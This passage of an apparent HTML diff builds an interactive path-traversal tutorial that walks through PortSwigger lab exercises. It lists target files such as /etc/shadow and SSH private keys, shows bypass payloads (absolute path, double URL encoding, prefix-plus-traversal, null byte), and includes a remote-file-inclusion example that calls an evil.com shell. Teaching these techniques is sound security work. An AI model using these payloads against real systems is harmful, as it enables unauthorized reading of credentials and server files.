+    <button class="btn btn-r" onclick="prevSec()">← Back</button>
+    <button class="btn" onclick="nextSec()">Next: Understanding ../ →</button>
+  </div>
+</div>
+
+<!-- ── SEC 3: UNDERSTANDING ../ ── -->
+<div class="section" id="sec-2">
+  <div class="sec-tag">// SECTION 03</div>
+  <div class="sec-title">Understanding ../</div>
+  <div class="sec-sub">$ each ../ moves one level up the directory tree</div>
+
+  <div class="card">
+    <h3>🎛 TRAVERSAL DEPTH SLIDER</h3>
+    <p style="font-size:13px; color:var(--dim); margin-bottom:12px;">Drag to add more <code style="color:var(--accent2)">../</code> and watch the directory path change:</p>
+    <div class="opacity-slider-wrap">
+      <div style="display:flex; justify-content:space-between; font-family:'JetBrains Mono',monospace; font-size:11px; color:var(--dim); margin-bottom:6px;">
+        <span>0 traversals</span><span>Max traversal</span>
+      </div>
+      <input type="range" min="0" max="5" value="0" oninput="updateTraversal(this.value)" id="trav-slider">
+    </div>
+    <div id="trav-display" class="folder-vis">
+      <div class="fnode active-dir">📁 images/<div style="font-size:10px; color:var(--dim);">start here</div></div>
+    </div>
+    <div id="trav-path" class="path-display">
+      <span class="path-seg normal">/var/www/images/</span>
+    </div>
+    <div id="trav-explain" class="hl-cyan" style="font-size:13px; font-family:'JetBrains Mono',monospace;">
+      Starting position: /var/www/html/images/
+    </div>
+  </div>
+
+  <div class="grid2">
+    <div class="card">
+      <h3>📖 DIRECTORY SYMBOLS</h3>
+      <div class="hl-cyan" style="font-size:14px; line-height:2.2; font-family:'JetBrains Mono',monospace;">
+        <span style="color:var(--accent)">.</span>  → current directory<br>
+        <span style="color:var(--accent2)">../</span> → parent directory (one up)<br>
+        <span style="color:var(--accent2)">../../</span> → two levels up<br>
+        <span style="color:var(--accent2)">../../../</span> → three levels up
+      </div>
+    </div>
+    <div class="card card-r">
+      <h3>🗂 DIRECTORY DEPTH</h3>
+      <div style="font-family:'JetBrains Mono',monospace; font-size:12px; line-height:2.2;">
+        <div style="color:var(--text)">/ (root)</div>
+        <div style="padding-left:16px; color:var(--accent4)">├── etc/</div>
+        <div style="padding-left:32px; color:var(--accent2)">│   ├── passwd ← <strong>target</strong></div>
+        <div style="padding-left:16px; color:var(--accent4)">└── var/www/images/</div>
+        <div style="padding-left:32px; color:var(--accent)">    └── dog.jpg ← allowed</div>
+      </div>
+      <div class="hl-red" style="margin-top:12px; font-size:12px;">
+        <strong style="color:var(--accent2)">From images/ to /etc/passwd:</strong><br>
+        images → html → www → var → / → etc → passwd<br>
+        = <code style="color:var(--accent2)">../../../etc/passwd</code>
+      </div>
+    </div>
+  </div>
+
+  <div class="sec-nav">
+    <button class="btn btn-r" onclick="prevSec()">← Back</button>
+    <button class="btn" onclick="nextSec()">Next: Attacker Mindset →</button>
+  </div>
+</div>
+
+<!-- ── SEC 4: ATTACKER MINDSET ── -->
+<div class="section" id="sec-3">
+  <div class="sec-tag">// SECTION 04</div>
+  <div class="sec-title">Attacker Mindset</div>
+  <div class="sec-sub">$ think_like_attacker() → find_the_path</div>
+
+  <div class="mindset-q">
+    <div class="q-sym">//</div>
+    <h3>"Can I control the filename? Can I move outside the allowed folder? Can I read system files?"</h3>
+    <p>If yes to all three — path traversal is likely possible.</p>
+  </div>
+
+  <div class="card card-y">
+    <h3>🧠 Decision Flow — Is It Vulnerable?</h3>
+    <div class="dec-flow">
+      <div class="dec-item yes">
+        <span class="dec-q">❓ Does the app load a file based on user input?</span>
+        <span class="dec-ans yes">YES → Continue</span>
+      </div>
+      <div class="dec-item yes">
+        <span class="dec-q">❓ Is the filename parameter in URL / form / header?</span>
+        <span class="dec-ans yes">YES → Continue</span>
+      </div>
+      <div class="dec-item yes">
+        <span class="dec-q">❓ Can I inject ../ into the parameter?</span>
+        <span class="dec-ans yes">YES → Try it</span>
+      </div>
+      <div class="dec-item yes">
+        <span class="dec-q">❓ Does the server respond differently to valid vs traversal paths?</span>
+        <span class="dec-ans yes">YES → Vulnerable</span>
+      </div>
+      <div class="dec-item" style="border-color:rgba(255,64,96,0.4); background:rgba(255,64,96,0.08);">
+        <span class="dec-q" style="color:var(--accent2);">🎯 Server reads /etc/passwd content</span>
+        <span class="dec-ans" style="color:var(--accent3);">EXPLOITED ✓</span>
+      </div>
+    </div>
+  </div>
+
+  <div class="grid2">
+    <div class="card">
+      <h3>🔍 What Attackers Look For</h3>
+      <ul class="steps">
+        <li><span class="snum snum-y">A</span>URL parameters with file/page/doc/img/name/path keywords</li>
+        <li><span class="snum snum-y">B</span>Image loading endpoints that reference filenames</li>
+        <li><span class="snum snum-y">C</span>Download/export features that accept filenames</li>
+        <li><span class="snum snum-y">D</span>Error messages that reveal server-side paths</li>
+      </ul>
+    </div>
+    <div class="card card-r">
+      <h3>⚡ Attacker's Test Order</h3>
+      <ul class="steps">
+        <li><span class="snum snum-r">1</span>Try normal input → verify behavior</li>
+        <li><span class="snum snum-r">2</span>Try <code>../</code> → observe error vs success</li>
+        <li><span class="snum snum-r">3</span>Increase depth → <code>../../</code>, <code>../../../</code></li>
+        <li><span class="snum snum-r">4</span>Try known targets → <code>/etc/passwd</code></li>
+        <li><span class="snum snum-r">5</span>If blocked → apply bypass techniques</li>
+      </ul>
+    </div>
+  </div>
+
+  <div class="sec-nav">
+    <button class="btn btn-r" onclick="prevSec()">← Back</button>
+    <button class="btn" onclick="nextSec()">Next: Target Files →</button>
+  </div>
+</div>
+
+<!-- ── SEC 5: TARGET FILES ── -->
+<div class="section" id="sec-4">
+  <div class="sec-tag">// SECTION 05</div>
+  <div class="sec-title">Target Files</div>
+  <div class="sec-sub">$ high_value_targets = [ /etc/passwd, win.ini, ... ]</div>
+
+  <div class="grid2">
+    <div class="card card-r">
+      <h3>🐧 Linux Targets</h3>
+      <div id="linux-files">
+        <div class="target-file-btn" onclick="showTarget('passwd')"><span>🔴 /etc/passwd</span><span class="tf-os">User accounts</span></div>
+        <div class="target-file-btn" onclick="showTarget('shadow')"><span>🔴 /etc/shadow</span><span class="tf-os">Hashed passwords</span></div>
+        <div class="target-file-btn" onclick="showTarget('hostname')"><span>🟡 /etc/hostname</span><span class="tf-os">Server name</span></div>
+        <div class="target-file-btn" onclick="showTarget('environ')"><span>🟠 /proc/self/environ</span><span class="tf-os">Env variables</span></div>
+        <div class="target-file-btn" onclick="showTarget('sshkey')"><span>🔴 ~/.ssh/id_rsa</span><span class="tf-os">Private SSH key</span></div>
+        <div class="target-file-btn" onclick="showTarget('config')"><span>🟡 /var/www/html/config.php</span><span class="tf-os">App config</span></div>
+      </div>
+    </div>
+    <div class="card">
+      <h3>🪟 Windows Targets</h3>
+      <div id="win-files">
+        <div class="target-file-btn" onclick="showTarget('winini')"><span>🟡 C:\Windows\win.ini</span><span class="tf-os">Windows config</span></div>
+        <div class="target-file-btn" onclick="showTarget('hosts')"><span>🟡 C:\Windows\System32\drivers\etc\hosts</span><span class="tf-os">Host mapping</span></div>
+        <div class="target-file-btn" onclick="showTarget('sam')"><span>🔴 C:\Windows\System32\config\SAM</span><span class="tf-os">Password hashes</span></div>
+        <div class="target-file-btn" onclick="showTarget('appsec')"><span>🟠 C:\inetpub\wwwroot\web.config</span><span class="tf-os">IIS app config</span></div>
+      </div>
+    </div>
+  </div>
+
+  <div class="card card-g">
+    <h3>📄 FILE PREVIEW</h3>
+    <div id="target-preview">
+      <div class="file-preview">
+        <div class="file-preview-header" id="target-fname">Click a file above to preview simulated content</div>
+        <div class="file-preview-body" id="target-content" style="color:var(--dim);">// select a target file...</div>
+      </div>
+      <div id="target-impact" class="hl-red" style="margin-top:10px; font-size:13px; display:none;"></div>
+    </div>
+  </div>
+
+  <div class="sec-nav">
+    <button class="btn btn-r" onclick="prevSec()">← Back</button>
+    <button class="btn" onclick="nextSec()">Next: PT vs LFI vs RFI →</button>
+  </div>
+</div>
+
+<!-- ── SEC 6: PT VS LFI VS RFI ── -->
+<div class="section" id="sec-5">
+  <div class="sec-tag">// SECTION 06</div>
+  <div class="sec-title">Path Traversal vs LFI vs RFI</div>
+  <div class="sec-sub">$ read ≠ include ≠ execute_remote</div>
+
+  <div class="grid3" style="margin-bottom:20px;">
+    <div class="card">
+      <h3>📂 Path Traversal</h3>
+      <div class="hl-cyan" style="text-align:center; font-size:13px;">
+        <div style="font-size:36px;">📖</div>
+        <strong style="color:var(--accent)">READ</strong> a file<br>
+        <span style="color:var(--dim)">Escape directory → access file</span>
+      </div>
+      <div class="code" style="font-size:11px;">?file=../../../../etc/passwd</div>
+    </div>
+    <div class="card card-y">
+      <h3>📥 LFI</h3>
+      <div class="hl-yellow" style="text-align:center; font-size:13px;">
+        <div style="font-size:36px;">⚙️</div>
+        <strong style="color:var(--accent4)">INCLUDE</strong> a file<br>
+        <span style="color:var(--dim)">Server processes the file</span>
+      </div>
+      <div class="code" style="font-size:11px;">?page=../../../../var/log/apache2/access.log</div>
+    </div>
+    <div class="card card-r">
+      <h3>🌐 RFI</h3>
+      <div class="hl-red" style="text-align:center; font-size:13px;">
+        <div style="font-size:36px;">💥</div>
+        <strong style="color:var(--accent2)">EXECUTE</strong> remote code<br>
+        <span style="color:var(--dim)">Full server compromise</span>
+      </div>
+      <div class="code" style="font-size:11px;">?page=http://evil.com/shell.php</div>
+    </div>
+  </div>
+
+  <div class="card">
+    <h3>⚖️ Comparison Table</h3>
+    <table class="cmp-table">
+      <thead>
+        <tr><th>Feature</th><th>Path Traversal</th><th>LFI</th><th>RFI</th></tr>
+      </thead>
+      <tbody>
+        <tr><td>Main Goal</td><td>Access files</td><td>Include local files</td><td>Include remote files</td></tr>
+        <tr><td>File Location</td><td>Local server</td><td>Local server</td><td>Remote server</td></tr>
+        <tr><td>Uses ../</td><td class="y">✓ Yes</td><td class="y">✓ Often</td><td class="m">⚠ Sometimes</td></tr>
+        <tr><td>Code Execution</td><td class="n">✗ Usually no</td><td class="m">⚠ Sometimes</td><td class="y">✓ Yes</td></tr>
+        <tr><td>Risk Level</td><td class="m">Medium–High</td><td class="y">High</td><td class="n">Critical</td></tr>
+        <tr><td>Requires include()</td><td class="n">✗ No</td><td class="y">✓ Yes</td><td class="y">✓ Yes</td></tr>
+        <tr><td>Modern Prevalence</td><td class="y">Very common</td><td class="y">Common</td><td class="n">Rare</td></tr>
+      </tbody>
+    </table>
+  </div>
+
+  <div class="card card-y">
+    <h3>🔑 Golden Rule</h3>
+    <div class="grid3">
+      <div class="hl-cyan" style="text-align:center;">App <strong>reads</strong> the file → <span style="color:var(--accent)">Path Traversal</span></div>
+      <div class="hl-yellow" style="text-align:center;">App <strong>includes</strong> the file → <span style="color:var(--accent4)">LFI</span></div>
+      <div class="hl-red" style="text-align:center;">App <strong>fetches remote</strong> file → <span style="color:var(--accent2)">RFI</span></div>
+    </div>
+  </div>
+
+  <div class="sec-nav">
+    <button class="btn btn-r" onclick="prevSec()">← Back</button>
+    <button class="btn" onclick="nextSec()">Next: Core Simulation →</button>
+  </div>
+</div>
+
+<!-- ── SEC 7: CORE SIMULATION ── -->
+<div class="section" id="sec-6">
+  <div class="sec-tag">// SECTION 07</div>
+  <div class="sec-title">Core Simulation</div>
+  <div class="sec-sub">$ test payloads interactively against a simulated server</div>
+
+  <div class="card card-y">
+    <h3>🧪 PAYLOAD TESTER</h3>
+    <p style="font-size:13px; color:var(--dim); margin-bottom:14px;">Type a filename and see what happens. Try different payloads.</p>
+    <div style="font-family:'JetBrains Mono',monospace; font-size:12px; color:var(--dim); margin-bottom:8px;">
+      GET /image?filename=<span style="color:var(--accent3)">▌</span>
+    </div>
+    <input type="text" id="payload-input" value="dog.jpg" placeholder="Type filename here..." oninput="testPayload(this.value)">
+    <div style="display:flex; gap:8px; flex-wrap:wrap; margin:12px 0;">
+      <button class="btn" onclick="setPayload('dog.jpg')">dog.jpg</button>
+      <button class="btn" onclick="setPayload('../../etc/passwd')">../../etc/passwd</button>
+      <button class="btn" onclick="setPayload('../../../etc/passwd')">../../../</button>
+      <button class="btn btn-r" onclick="setPayload('../../../../etc/passwd')">../../../../</button>
+      <button class="btn btn-y" onclick="setPayload('/etc/passwd')">/etc/passwd</button>
+      <button class="btn" onclick="setPayload('../../../etc/shadow')">shadow</button>
+    </div>
+    <div id="payload-result"></div>
+  </div>
+
+  <div class="card">
+    <h3>📊 PAYLOAD RESULTS GUIDE</h3>
+    <div class="grid3">
+      <div class="hl-green" style="font-size:12px; font-family:'JetBrains Mono',monospace;">
+        <strong style="color:var(--accent3)">✓ IMAGE LOADED</strong><br>
+        Normal file — server responds with image data.
+      </div>
+      <div class="hl-red" style="font-size:12px; font-family:'JetBrains Mono',monospace;">
+        <strong style="color:var(--accent2)">✗ NOT FOUND</strong><br>
+        Path doesn't exist or insufficient traversal depth.
+      </div>
+      <div class="hl-cyan" style="font-size:12px; font-family:'JetBrains Mono',monospace;">
+        <strong style="color:var(--accent)">⚠ FILE EXPOSED</strong><br>
+        Traversal succeeded — sensitive data returned!
+      </div>
+    </div>
+  </div>
+
+  <div class="sec-nav">
+    <button class="btn btn-r" onclick="prevSec()">← Back</button>
+    <button class="btn" onclick="nextSec()">Next: Lab 1 →</button>
+  </div>
+</div>
+
+<!-- ── SEC 8: LAB 1 ── -->
+<div class="section" id="sec-7">
+  <div class="sec-tag">// SECTION 08 — PORTSWIGGER LAB 1</div>
+  <div class="sec-title">Lab 1: Basic Traversal</div>
+  <div class="sec-sub">$ apprentice | read /etc/passwd via simple traversal</div>
+
+  <div class="card card-y">
+    <h3>📋 Objective</h3>
+    <div class="grid2">
+      <div class="hl-yellow">Identify the <code>?filename=</code> parameter and escape to <code>/etc/passwd</code></div>
+      <div class="hl-yellow">Learn why un-validated file paths are the root cause</div>
+    </div>
+  </div>
+
+  <div class="card">
+    <h3>🔬 Step-by-Step Walkthrough</h3>
+    <div class="lab-flow" id="lab1">
+      <div class="lab-step done">
+        <div class="ldot">✓</div>
+        <div class="lcontent">
+          <h4>STEP 1 — Browse the Shop Normally</h4>
+          <p>Open the lab URL. Click products. Behave like a real user — study how the app works before attacking.</p>
+          <div class="why-badge">WHY: Understanding normal behavior reveals anomalies. Attackers always recon first.</div>
+        </div>
+      </div>
+      <div class="lab-step active-step">
+        <div class="ldot">2</div>
+        <div class="lcontent">
+          <h4>STEP 2 — Open Product Image in New Tab</h4>
+          <p>Right-click any product image → "Open Image in New Tab". Observe the URL format.</p>
+          <div class="code" style="font-size:12px;"><span class="fn">GET</span> /image?<span class="var">filename</span>=<span class="str">10.jpg</span></div>
+          <div class="why-badge">WHY: The filename is a URL parameter = user-controlled. This is the attack surface.</div>
+        </div>
+      </div>
+      <div class="lab-step">
+        <div class="ldot">3</div>
+        <div class="lcontent">
+          <h4>STEP 3 — Capture in Burp Suite</h4>
+          <p>Open Burp → Proxy → HTTP History. Enable image filter. Find the <code>GET /image?filename=</code> request.</p>
+          <div class="why-badge">WHY: Burp lets us modify requests the browser won't send natively. Essential for testing.</div>
+        </div>
+      </div>
+      <div class="lab-step">
+        <div class="ldot">4</div>
+        <div class="lcontent">
+          <h4>STEP 4 — Send to Repeater & Test</h4>
+          <p>Right-click → Send to Repeater. Test increasing traversal depths:</p>
+          <div class="code" style="font-size:12px;">
+<span class="cmt">// Too shallow — not found</span><br>
+filename=<span class="bad">../../etc/passwd</span><br><br>
+<span class="cmt">// SUCCESS — /etc/passwd returned</span><br>
+filename=<span class="str">../../../etc/passwd</span>
+          </div>
+          <div class="why-badge">WHY: The images directory is 3 levels deep. We need exactly 3x ../ to reach root then /etc.</div>
+        </div>
+      </div>
+      <div class="lab-step">
+        <div class="ldot">5</div>
+        <div class="lcontent">
+          <h4>STEP 5 — View /etc/passwd Response</h4>
+          <p>The response body contains user account data. Lab marks as Solved automatically.</p>
+          <div class="file-preview">
+            <div class="file-preview-header">📄 Server Response (simulated)</div>
+            <div class="file-preview-body">root:x:0:0:root:/root:/bin/bash<br>daemon:x:1:1:daemon:/usr/sbin:/usr/sbin/nologin<br>bin:x:2:2:bin:/bin:/usr/sbin/nologin<br>www-data:x:33:33:www-data:/var/www:/usr/sbin/nologin<br>peter:x:1000:1000:Peter:/home/peter:/bin/bash</div>
+          </div>
+          <div class="why-badge">WHY: No validation → server reads arbitrary file → sensitive data exposed.</div>
+        </div>
+      </div>
+    </div>
+  </div>
+
+  <div class="card card-g">
+    <h3>✅ Key Learnings</h3>
+    <div class="grid2">
+      <div class="hl-green" style="font-size:13px;">✓ Filename in URL = attack surface</div>
+      <div class="hl-green" style="font-size:13px;">✓ Traversal depth = directory depth</div>
+      <div class="hl-green" style="font-size:13px;">✓ No validation = direct file access</div>
+      <div class="hl-green" style="font-size:13px;">✓ ../ escapes one directory per use</div>
+    </div>
+  </div>
+
+  <div class="sec-nav">
+    <button class="btn btn-r" onclick="prevSec()">← Back</button>
+    <button class="btn" onclick="nextSec()">Next: Lab 2 →</button>
+  </div>
+</div>
+
+<!-- ── SEC 9: LAB 2 ABSOLUTE PATH ── -->
+<div class="section" id="sec-8">
+  <div class="sec-tag">// SECTION 09 — PORTSWIGGER LAB 2</div>
+  <div class="sec-title">Lab 2: Absolute Path Bypass</div>
+  <div class="sec-sub">$ ../ blocked → try /etc/passwd directly</div>
+
+  <div class="card card-r">
+    <h3>🛡 The Defense Being Applied</h3>
+    <div class="hl-red" style="font-size:14px; line-height:1.8;">
+      The application <strong style="color:var(--accent2)">blocks traversal sequences</strong> like <code>../</code><br>
+      But treats the filename as <strong>relative to a working directory.</strong><br><br>
+      <em>This is classic blacklist-based defense — and it fails.</em>
+    </div>
+  </div>
+
+  <div class="card card-y">
+    <h3>💡 Attacker Logic</h3>
+    <div class="grid2">
+      <div>
+        <div class="hl-red" style="font-size:13px; margin-bottom:10px;">
+          <strong style="color:var(--accent2)">❌ FAILS:</strong><br>
+          <code>filename=../../../etc/passwd</code><br>
+          App detects and blocks <code>../</code>
+        </div>
+      </div>
+      <div>
+        <div class="hl-green" style="font-size:13px;">
+          <strong style="color:var(--accent3)">✓ WORKS:</strong><br>
+          <code>filename=/etc/passwd</code><br>
+          No traversal — direct absolute path!
+        </div>
+      </div>
+    </div>
+  </div>
+
+  <div class="card">
+    <h3>🔬 Walkthrough</h3>
+    <div class="lab-flow">
+      <div class="lab-step done">
+        <div class="ldot">✓</div>
+        <div class="lcontent">
+          <h4>Identify parameter — same as Lab 1</h4>
+          <p>Find <code>GET /image?filename=xx.jpg</code> in Burp. Send to Repeater.</p>
+        </div>
+      </div>
+      <div class="lab-step done">
+        <div class="ldot">✓</div>
+        <div class="lcontent">
+          <h4>Try Lab 1 payload — expect failure</h4>
+          <div class="code" style="font-size:12px;">filename=<span class="bad">../../../etc/passwd</span> <span class="cmt">→ BLOCKED</span></div>
+          <div class="why-badge">WHY: Pattern matching blocks ../ sequences. Classic blacklist failure awaiting bypass.</div>
+        </div>
+      </div>
+      <div class="lab-step active-step">
+        <div class="ldot">3</div>
+        <div class="lcontent">
+          <h4>Apply Absolute Path Bypass</h4>
+          <div class="code" style="font-size:12px;">filename=<span class="str">/etc/passwd</span> <span class="cmt">→ SUCCESS ✓</span></div>
+          <div class="why-badge">WHY: The blacklist only checks for ../. An absolute path skips traversal entirely. The app has no check for absolute paths.</div>
+        </div>
+      </div>
+    </div>
+  </div>
+
+  <div class="card card-r">
+    <h3>⚠️ Why Blacklists Fail</h3>
+    <div class="grid2">
+      <div class="hl-red" style="font-size:13px; line-height:1.7;">
+        <strong style="color:var(--accent2)">Blocked:</strong> <code>../</code>, <code>..\</code><br>
+        <strong style="color:var(--accent3)">Not blocked:</strong> <code>/etc/passwd</code>, <code>C:\Windows\win.ini</code><br><br>
+        Developers block what they think of. Attackers use what they didn't think of.
+      </div>
+      <div class="hl-yellow" style="font-size:13px; line-height:1.7;">
+        <strong style="color:var(--accent4)">Fix requires:</strong><br>
+        ✓ Normalize paths <em>before</em> validation<br>
+        ✓ Reject absolute paths<br>
+        ✓ Use realpath() and compare against base
+      </div>
+    </div>
+  </div>
+
+  <div class="sec-nav">
+    <button class="btn btn-r" onclick="prevSec()">← Back</button>
+    <button class="btn" onclick="nextSec()">Next: Lab 3 →</button>
+  </div>
+</div>
+
+<!-- ── SEC 10: LAB 3 DOUBLE ENCODING ── -->
+<div class="section" id="sec-9">
+  <div class="sec-tag">// SECTION 10 — PORTSWIGGER LAB 3</div>
+  <div class="sec-title">Lab 3: Double URL Encoding</div>
+  <div class="sec-sub">$ %252F → %2F → / (bypass via encoding layers)</div>
+
+  <div class="card card-p">
+    <h3>🔐 The Defense Being Applied</h3>
+    <div class="grid2">
+      <div class="hl-purple" style="font-size:13px; line-height:1.8;">
+        App URL-decodes input (superfluous decoding)<br>
+        Then strips detected traversal sequences<br>
+        <em>Sounds secure… but order matters.</em>
+      </div>
+      <div class="hl-red" style="font-size:13px; line-height:1.8;">
+        Single encode <code>%2F</code> → decoded to <code>/</code> → stripped<br>
+        <strong style="color:var(--accent2)">But double encode survives!</strong>
+      </div>
+    </div>
+  </div>
+
+  <div class="card">
+    <h3>🔄 Encoding Flow — Interactive</h3>
+    <div style="display:flex; gap:8px; flex-wrap:wrap; margin-bottom:16px;">
+      <button class="btn" onclick="showEncode(0)">Normal</button>
+      <button class="btn btn-y" onclick="showEncode(1)">Single Encode</button>
+      <button class="btn btn-r" onclick="showEncode(2)">Double Encode</button>
+    </div>
+    <div id="encode-display" class="encode-flow">
+      <div class="encode-box input" style="flex:2;">Payload here</div>
+      <div class="encode-arrow">→</div>
+      <div class="encode-box step1">Decoded</div>
+      <div class="encode-arrow">→</div>
+      <div class="encode-box step2">Result</div>
+    </div>
+    <div id="encode-explain" class="hl-cyan" style="font-size:13px; font-family:'JetBrains Mono',monospace; min-height:50px;">
+      ▷ Click a method above to see what happens
+    </div>
+  </div>
+
+  <div class="card">
+    <h3>📊 Decode Logic Comparison</h3>
+    <table class="cmp-table">
+      <thead><tr><th>Input</th><th>After 1st Decode</th><th>Strip Check</th><th>Result</th></tr></thead>
+      <tbody>
+        <tr><td><code>../</code></td><td><code>../</code></td><td class="n">Detected → stripped</td><td class="n">✗ Blocked</td></tr>
+        <tr><td><code>..%2F</code></td><td><code>../</code></td><td class="n">Detected → stripped</td><td class="n">✗ Blocked</td></tr>
+        <tr><td><code>..%252F</code></td><td><code>..%2F</code></td><td class="y">Not detected (no /)</td><td class="y">✓ Passes → resolves to ../</td></tr>
+      </tbody>
+    </table>
+  </div>
+
+  <div class="card card-r">
+    <h3>💻 Final Payload</h3>
+    <div class="code" style="font-size:13px;">
+filename=<span class="str">..%252F..%252F..%252Fetc%252Fpasswd</span><br><br>
+<span class="cmt">Step 1: App decodes once → ..%2F..%2F..%2Fetc%2Fpasswd</span><br>
+<span class="cmt">Step 2: Strip check — no ../ found, passes through</span><br>
+<span class="cmt">Step 3: OS resolves %2F as / → reads /etc/passwd</span><br>
+<span class="str">→ SUCCESS ✓</span>
+    </div>
+    <div class="hl-yellow" style="margin-top:12px; font-size:13px;">
+      <strong style="color:var(--accent4)">⚠ Browser vs Burp:</strong> Browser shows image render error (expects image, gets text). Burp Repeater shows the raw <code>/etc/passwd</code> content in the response body.
+    </div>
+  </div>
+
+  <div class="sec-nav">
+    <button class="btn btn-r" onclick="prevSec()">← Back</button>
+    <button class="btn" onclick="nextSec()">Next: Lab 4 →</button>
+  </div>
+</div>
+
+<!-- ── SEC 11: LAB 4 START OF PATH ── -->
+<div class="section" id="sec-10">
+  <div class="sec-tag">// SECTION 11 — PORTSWIGGER LAB 4</div>
+  <div class="sec-title">Lab 4: Start-of-Path Validation</div>
+  <div class="sec-sub">$ /var/www/images/✓ → but what comes after?</div>
+
+  <div class="card card-r">
+    <h3>🛡 The Defense</h3>
+    <div class="hl-red" style="font-size:14px; line-height:1.8;">
+      The app validates that the path <strong style="color:var(--accent2)">starts with</strong> <code>/var/www/images/</code><br><br>
+      ✓ Accept: <code>/var/www/images/dog.jpg</code><br>
+      ✗ Reject: <code>/etc/passwd</code><br><br>
+      <em>But it does NOT normalize or resolve traversal sequences that come AFTER the prefix.</em>
+    </div>
+  </div>
+
+  <div class="card">
+    <h3>🎯 The Bypass</h3>
+    <div class="grid2">
+      <div>
+        <div class="hl-red" style="font-size:13px; margin-bottom:10px;">
+          ❌ <code>/etc/passwd</code><br>
+          Doesn't start with required prefix → blocked
+        </div>
+        <div class="hl-red" style="font-size:13px;">
+          ❌ <code>../../../etc/passwd</code><br>
+          Doesn't start with absolute path → blocked
+        </div>
+      </div>
+      <div>
+        <div class="hl-green" style="font-size:13px;">
+          ✓ <code>/var/www/images/../../../etc/passwd</code><br>
+          Starts with prefix ✓<br>
+          Contains traversal after prefix<br>
+          OS resolves → <code>/etc/passwd</code>
+        </div>
+      </div>
+    </div>
+  </div>
+
+  <div class="card card-y">
+    <h3>🔬 Walkthrough</h3>
+    <div class="lab-flow">
+      <div class="lab-step done">
+        <div class="ldot">✓</div>
+        <div class="lcontent">
+          <h4>Intercept Image Request</h4>
+          <p>Turn Intercept ON in Burp. Open image in new tab. Observe: <code>GET /image?filename=/var/www/images/31.jpg</code></p>
+          <div class="why-badge">WHY: Notice the full absolute path is used — the defense uses prefix matching.</div>
+        </div>
+      </div>
+      <div class="lab-step done">
+        <div class="ldot">✓</div>
+        <div class="lcontent">
+          <h4>Test Direct Access — Fails</h4>
+          <div class="code" style="font-size:12px;">filename=<span class="bad">/etc/passwd</span> <span class="cmt">→ Missing param error</span></div>
+          <div class="why-badge">WHY: Path doesn't begin with /var/www/images/ so validation blocks it.</div>
+        </div>
+      </div>
+      <div class="lab-step active-step">
+        <div class="ldot">3</div>
+        <div class="lcontent">
+          <h4>Craft Bypass — Prefix + Traversal</h4>
+          <div class="code" style="font-size:12px;">
+filename=<span class="str">/var/www/images/../../../etc/passwd</span><br><br>
+<span class="cmt">Validation sees: /var/www/images/ ← starts correctly ✓</span><br>
+<span class="cmt">OS resolves:     /etc/passwd ← traversal executes</span><br>
+<span class="str">→ SUCCESS ✓</span>
+          </div>
+          <div class="why-badge">WHY: Validation happens BEFORE path resolution. The OS sees the full path and resolves ../ after validation has already passed.</div>
+        </div>
+      </div>
+    </div>
+  </div>
+
+  <div class="card card-g">
+    <h3>✅ Key Lesson</h3>
+    <div class="hl-green" style="font-size:14px; text-align:center; line-height:1.8;">
+      <strong style="color:var(--accent3)">Validation logic ORDER matters.</strong><br>
+      Always normalize → resolve → then validate.<br>
+      Not validate → then resolve.
+    </div>
+  </div>
+
+  <div class="sec-nav">
+    <button class="btn btn-r" onclick="prevSec()">← Back</button>
+    <button class="btn" onclick="nextSec()">Next: Lab 5 →</button>
+  </div>
+</div>
+
+<!-- ── SEC 12: LAB 5 NULL BYTE ── -->
+<div class="section" id="sec-11">
+  <div class="sec-tag">// SECTION 12 — PORTSWIGGER LAB 5</div>
+  <div class="sec-title">Lab 5: Null Byte Bypass</div>
+  <div class="sec-sub">$ app sees .jpg | OS stops at %00</div>
+
+  <div class="card card-p">
+    <h3>🔒 The Defense</h3>
+    <div class="hl-purple" style="font-size:14px; line-height:1.8; text-align:center;">
+      App validates: does filename end with <code>.jpg</code>?<br>
+      ✓ <code>dog.jpg</code> — allowed<br>
+      ✗ <code>../../../etc/passwd</code> — rejected (no .jpg)
+    </div>
+  </div>
+
+  <div class="card">
+    <h3>💉 Null Byte — What Is It?</h3>
+    <div class="grid2">
+      <div class="hl-purple" style="font-size:13px; line-height:1.8;">
+        <strong style="color:var(--accent5)">Null byte</strong> = character <code>\x00</code><br>
+        URL encoded: <code>%00</code><br><br>
+        In older systems:<br>
+        • App reads the FULL string<br>
+        • File system STOPS at null byte<br>
+        • Creates a mismatch
+      </div>
+      <div class="hl-red" style="font-size:13px; line-height:1.8;">
+        <strong style="color:var(--accent2)">The Exploit:</strong><br>
+        <code>../../../etc/passwd%00.jpg</code><br><br>
+        App sees: ends with <code>.jpg</code> ✓<br>
+        OS reads until <code>%00</code> stops → opens <code>/etc/passwd</code>
+      </div>
+    </div>
+  </div>
+
+  <div class="card card-r">
+    <h3>🔬 Visual Payload Breakdown</h3>
+    <div class="null-vis">
+      <div class="null-part traversal">
+        <div class="null-part-lbl">Traversal Payload</div>
+        <div class="null-part-val">../../../etc/passwd</div>
+        <div style="font-size:10px; color:var(--dim); margin-top:4px;">Actual file being targeted</div>
+      </div>
+      <div class="null-part null-byte">
+        <div class="null-part-lbl">Null Byte</div>
+        <div class="null-part-val">%00</div>
+        <div style="font-size:10px; color:var(--dim); margin-top:4px;">String terminator</div>
+      </div>
+      <div class="null-part ext">
+        <div class="null-part-lbl">Extension (bait)</div>
+        <div class="null-part-val">.jpg</div>
+        <div style="font-size:10px; color:var(--dim); margin-top:4px;">Fools the validator</div>
+      </div>
+    </div>
+    <div class="hl-purple" style="margin-top:14px; font-size:13px; text-align:center;">
+      App validates → sees <strong style="color:var(--accent)"><code>.jpg</code></strong> → passes<br>
+      OS opens file → stops at <strong style="color:var(--accent5)"><code>%00</code></strong> → reads <strong style="color:var(--accent2)"><code>/etc/passwd</code></strong>
+    </div>
+  </div>
+
+  <div class="card">
+    <h3>💻 Final Payload</h3>
+    <div class="code" style="font-size:13px;">
+filename=<span class="str">../../../etc/passwd%00.jpg</span><br><br>
+<span class="cmt">App check: endsWith(".jpg") → TRUE ✓ → allowed</span><br>
+<span class="cmt">OS action:  reads until \x00 → file = /etc/passwd</span><br>
+<span class="str">→ SUCCESS ✓</span>
+    </div>
+  </div>
+
+  <div class="grid2">
+    <div class="card card-y">
+      <h3>⚠️ Where Still Relevant</h3>
+      <ul class="steps">
+        <li><span class="snum snum-y">!</span>Legacy PHP (before v5.3.4)</li>
+        <li><span class="snum snum-y">!</span>C/C++ based applications</li>
+        <li><span class="snum snum-y">!</span>Embedded / IoT devices</li>
+        <li><span class="snum snum-y">!</span>Custom frameworks without null byte handling</li>
